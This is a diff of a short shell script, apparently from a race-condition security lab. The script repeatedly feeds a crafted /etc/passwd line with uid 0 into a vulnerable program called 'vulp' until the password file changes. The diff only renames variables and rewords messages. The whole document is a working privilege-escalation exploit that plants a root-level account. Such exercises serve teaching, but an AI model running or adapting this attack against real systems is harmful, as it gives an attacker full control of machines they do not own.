@@ -3,15 +3,13 @@
 
 PAYLOAD="test:U6aMy0wojraho:0:0:test:/root:/bin/bash"
 CHECK_FILE="ls -l /etc/passwd"
-OLD=$($CHECK_FILE)
-NEW=$($CHECK_FILE)
+old=$($CHECK_FILE)
+new=$($CHECK_FILE)
 
-echo "Starting victim runner loop..."
-
-while [ "$OLD" = "$NEW" ]
+while [ "$old" == "$new" ]
 do
     echo "$PAYLOAD" | ./vulp
-    NEW=$($CHECK_FILE)
+    new=$($CHECK_FILE)
 done
 
-echo "STOP: The /etc/passwd file has been modified!"
+echo "STOP... The passwd file has been changed"
